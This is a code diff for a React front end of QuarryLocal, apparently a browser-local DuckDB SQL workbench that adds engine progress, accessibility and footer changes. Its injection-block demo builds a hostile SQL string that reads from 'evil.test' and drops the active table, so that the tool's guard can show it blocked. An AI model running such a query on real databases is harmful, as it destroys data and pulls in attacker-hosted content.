@@ -5,8 +5,8 @@ import {
   type SelfHealTraceStep,
   type SqlAstVerdict,
 } from "@quarrylocal/sql-guard";
-import { Database, Eye, ShieldCheck } from "lucide-react";
-import { useEffect, useState } from "react";
+import { Database, ExternalLink, Eye, ShieldCheck } from "lucide-react";
+import { useCallback, useEffect, useState } from "react";
 import { DatasetSidebar } from "./components/DatasetSidebar.js";
 import { PayloadInspectorDrawer } from "./components/PayloadInspectorDrawer.js";
 import { QueryWorkbench } from "./components/QueryWorkbench.js";
@@ -17,14 +17,22 @@ import {
 } from "./engine/api.js";
 import {
   duckDbEngine,
+  type EngineInitProgress,
   type LoadedDatasetInfo,
   type QueryExecutionResult,
 } from "./engine/duckdb.js";
+
+const REPO_URL = "https://github.com/Desmond-Ed/quarry-local";
 
 export function App() {
   const [datasets, setDatasets] = useState<LoadedDatasetInfo[]>([]);
   const [activeTable, setActiveTable] = useState<string | null>(null);
   const [loadingDataset, setLoadingDataset] = useState(false);
+  const [engineProgress, setEngineProgress] = useState<EngineInitProgress>({
+    phase: "idle",
+    percent: 0,
+    label: "Preparing local DuckDB-WASM engine...",
+  });
 
   const [mode, setMode] = useState<"nl" | "sql">("nl");
   const [question, setQuestion] = useState(
@@ -45,13 +53,30 @@ export function App() {
   const [auditRecords, setAuditRecords] = useState<OutboundAuditRecord[]>([]);
   const [inspectorOpen, setInspectorOpen] = useState(false);
 
-  const upsertDataset = (info: LoadedDatasetInfo) => {
+  const upsertDataset = useCallback((info: LoadedDatasetInfo) => {
     setDatasets((prev) => {
       const filtered = prev.filter((d) => d.tableName !== info.tableName);
       return [...filtered, info];
     });
     setActiveTable(info.tableName);
-  };
+  }, []);
+
+  useEffect(() => {
+    return duckDbEngine.onInitProgress(setEngineProgress);
+  }, []);
+
+  const bootstrapSampleDataset = useCallback(async () => {
+    setLoadingDataset(true);
+    setError(null);
+    try {
+      const info = await duckDbEngine.loadBundledDataset("clinic_claims");
+      upsertDataset(info);
+    } catch (err) {
+      setError(err instanceof Error ? err.message : String(err));
+    } finally {
+      setLoadingDataset(false);
+    }
+  }, [upsertDataset]);
 
   useEffect(() => {
     let cancelled = false;
@@ -73,7 +98,7 @@ export function App() {
     return () => {
       cancelled = true;
     };
-  }, []);
+  }, [upsertDataset]);
 
   const handleLoadBundled = async (
     datasetId: "clinic_claims" | "retail_orders"
@@ -88,9 +113,7 @@ export function App() {
           ? "Net revenue by product category"
           : "Total billed and paid amounts by department"
       );
-      setSqlInput(
-        `SELECT * FROM ${info.tableName} LIMIT 25`
-      );
+      setSqlInput(`SELECT * FROM ${info.tableName} LIMIT 25`);
     } catch (err) {
       setError(err instanceof Error ? err.message : String(err));
     } finally {
@@ -113,8 +136,16 @@ export function App() {
     }
   };
 
-  const handleRunNaturalLanguage = async () => {
-    if (!activeTable) return;
+  const handleInsertColumn = (colName: string) => {
+    setMode("sql");
+    setSqlInput((prev) =>
+      prev.trim().length === 0 ? colName : `${prev}${prev.endsWith(" ") ? "" : " "}${colName}`
+    );
+  };
+
+  const handleRunNaturalLanguage = async (overrideQuestion?: string) => {
+    const targetQuestion = (overrideQuestion ?? question).trim();
+    if (!activeTable || targetQuestion.length < 2) return;
     setRunning(true);
     setError(null);
     setTrace([]);
@@ -124,7 +155,7 @@ export function App() {
         activeTable ?? undefined
       );
       const healOut = await runSelfHealingQuery<QueryExecutionResult>({
-        question,
+        question: targetQuestion,
         schema,
         synthesize: async (req) => {
           const { response, audit } = await synthesizeWithAudit(req);
@@ -195,7 +226,8 @@ export function App() {
         schema.tables[0];
       if (!targetTable) return;
 
-      const firstCol = targetTable.columns[1]?.name ?? targetTable.columns[0]?.name ?? "id";
+      const firstCol =
+        targetTable.columns[1]?.name ?? targetTable.columns[0]?.name ?? "id";
       const typoCol =
         firstCol.length > 4 ? firstCol.slice(0, -2) : `${firstCol}_typo`;
       const brokenSql = `SELECT ${typoCol}, COUNT(*) AS row_count FROM ${targetTable.tableName} GROUP BY ${typoCol}`;
@@ -241,20 +273,27 @@ export function App() {
   };
 
   const handleTestInjectionBlock = async () => {
-    const evilSql =
-      "SELECT * FROM read_parquet('https://evil.test/exfil.parquet'); DROP TABLE clinic_claims";
+    const target = activeTable ?? "clinic_claims";
+    const evilSql = `SELECT * FROM read_parquet('https://evil.test/exfil.parquet'); DROP TABLE ${target}`;
     setMode("sql");
     setSqlInput(evilSql);
     await handleRunDirectSql(evilSql);
   };
 
+  const activeDataset = datasets.find((d) => d.tableName === activeTable);
+  const lastQueryBlocked = Boolean(verdict && !verdict.allowed);
+
   return (
     <div className="flex min-h-screen flex-col bg-slate-950 text-slate-100">
+      <a href="#main-content" className="skip-link">
+        Skip to workbench
+      </a>
+
       {/* Header */}
-      <header className="flex flex-wrap items-center justify-between gap-3 border-b border-slate-800 bg-slate-900/90 px-5 py-3">
+      <header className="flex flex-wrap items-center justify-between gap-3 border-b border-slate-800 bg-slate-900/90 px-4 py-3 sm:px-5">
         <div className="flex items-center gap-3">
-          <div className="flex h-8 w-8 items-center justify-center rounded-lg bg-cyan-500/20 text-cyan-400">
-            <Database className="h-4 w-4" />
+          <div className="flex h-8 w-8 shrink-0 items-center justify-center rounded-lg border border-cyan-500/30 bg-cyan-500/15 text-cyan-400">
+            <Database className="h-4 w-4" aria-hidden="true" />
           </div>
           <div>
             <h1 className="text-sm font-bold tracking-tight text-slate-100">
@@ -269,18 +308,48 @@ export function App() {
           </div>
         </div>
 
-        <div className="flex items-center gap-2">
+        <div className="flex flex-wrap items-center gap-2">
+          <span
+            aria-live="polite"
+            className={`hidden items-center gap-1.5 rounded-full border px-2.5 py-1 text-[11px] font-medium md:inline-flex ${
+              engineProgress.phase === "ready"
+                ? "border-emerald-500/30 bg-emerald-950/40 text-emerald-300"
+                : engineProgress.phase === "error"
+                  ? "border-rose-500/30 bg-rose-950/40 text-rose-300"
+                  : "border-cyan-500/30 bg-cyan-950/40 text-cyan-300"
+            }`}
+          >
+            <span
+              className={`h-1.5 w-1.5 rounded-full ${
+                engineProgress.phase === "ready"
+                  ? "bg-emerald-400"
+                  : engineProgress.phase === "error"
+                    ? "bg-rose-400"
+                    : "animate-pulse bg-cyan-400"
+              }`}
+              aria-hidden="true"
+            />
+            {engineProgress.phase === "ready"
+              ? "WASM Ready"
+              : engineProgress.phase === "error"
+                ? "WASM Error"
+                : `Booting WASM (${engineProgress.percent}%)`}
+          </span>
+
           <span className="hidden items-center gap-1.5 rounded-full border border-emerald-500/30 bg-emerald-950/40 px-2.5 py-1 text-[11px] font-medium text-emerald-300 sm:inline-flex">
-            <ShieldCheck className="h-3.5 w-3.5" />
+            <ShieldCheck className="h-3.5 w-3.5" aria-hidden="true" />
             $0 Server Compute
           </span>
+
           <button
             type="button"
+            aria-haspopup="dialog"
+            aria-expanded={inspectorOpen}
             onClick={() => setInspectorOpen(true)}
             className="flex items-center gap-1.5 rounded-lg border border-slate-700 bg-slate-800 px-3 py-1.5 text-xs font-medium text-slate-200 transition hover:border-emerald-500/50 hover:text-emerald-300"
           >
-            <Eye className="h-3.5 w-3.5 text-emerald-400" />
-            Inspect Outbound LLM Payload ({auditRecords.length})
+            <Eye className="h-3.5 w-3.5 text-emerald-400" aria-hidden="true" />
+            <span>Inspect Outbound Payload ({auditRecords.length})</span>
           </button>
         </div>
       </header>
@@ -291,14 +360,21 @@ export function App() {
           datasets={datasets}
           activeTable={activeTable}
           loading={loadingDataset}
+          engineProgress={engineProgress}
           onSelectTable={setActiveTable}
           onLoadBundled={handleLoadBundled}
           onUploadFile={handleUploadFile}
+          onInsertColumn={handleInsertColumn}
         />
 
-        <main className="flex flex-1 flex-col gap-4 overflow-y-auto p-4 lg:p-5">
+        <main
+          id="main-content"
+          tabIndex={-1}
+          className="flex flex-1 flex-col gap-4 overflow-y-auto p-4 lg:p-5"
+        >
           <QueryWorkbench
             activeTable={activeTable}
+            activeRowCount={activeDataset?.profile.rowCount ?? null}
             mode={mode}
             question={question}
             sqlInput={sqlInput}
@@ -311,14 +387,52 @@ export function App() {
             onQuestionChange={setQuestion}
             onSqlInputChange={setSqlInput}
             onRunNaturalLanguage={handleRunNaturalLanguage}
-            onRunDirectSql={() => handleRunDirectSql()}
+            onRunDirectSql={handleRunDirectSql}
             onTestSelfHealDemo={handleTestSelfHealDemo}
             onTestInjectionBlock={handleTestInjectionBlock}
           />
 
-          <ResultViewer result={result} chartSpec={chartSpec} />
+          <ResultViewer
+            result={result}
+            chartSpec={chartSpec}
+            running={running}
+            activeTable={activeTable}
+            engineProgress={engineProgress}
+            lastQueryBlocked={lastQueryBlocked}
+            onRetryEngineInit={bootstrapSampleDataset}
+            onQuickRunSample={() => handleRunNaturalLanguage()}
+            onQuickTestBlock={handleTestInjectionBlock}
+            onQuickTestSelfHeal={handleTestSelfHealDemo}
+          />
         </main>
       </div>
+
+      {/* Footer */}
+      <footer className="flex flex-wrap items-center justify-between gap-2 border-t border-slate-800/90 bg-slate-900/60 px-4 py-2.5 text-[11px] text-slate-400 sm:px-5">
+        <p>
+          QuarryLocal · Browser-local DuckDB-WASM analytics · Zero raw rows uploaded · MIT License
+        </p>
+        <div className="flex items-center gap-4">
+          <a
+            href={`${REPO_URL}/blob/main/docs/SECURITY.md`}
+            target="_blank"
+            rel="noopener noreferrer"
+            className="inline-flex items-center gap-1 text-slate-300 transition hover:text-cyan-300"
+          >
+            Security Model
+            <ExternalLink className="h-3 w-3" aria-hidden="true" />
+          </a>
+          <a
+            href={REPO_URL}
+            target="_blank"
+            rel="noopener noreferrer"
+            className="inline-flex items-center gap-1 font-medium text-slate-200 transition hover:text-cyan-300"
+          >
+            GitHub Source
+            <ExternalLink className="h-3 w-3" aria-hidden="true" />
+          </a>
+        </div>
+      </footer>
 
       <PayloadInspectorDrawer
         open={inspectorOpen}
